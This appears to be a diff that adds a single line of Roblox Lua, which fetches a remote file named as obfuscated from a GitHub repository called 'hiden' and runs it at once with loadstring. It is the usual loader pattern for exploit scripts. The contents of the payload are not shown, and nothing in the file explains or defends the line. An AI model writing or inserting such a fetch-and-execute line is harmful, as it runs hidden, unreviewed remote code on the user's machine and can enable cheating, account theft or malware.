@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/xxbro4034-ctrl/hiden/refs/heads/main/obfuscated.lua.txt"))()
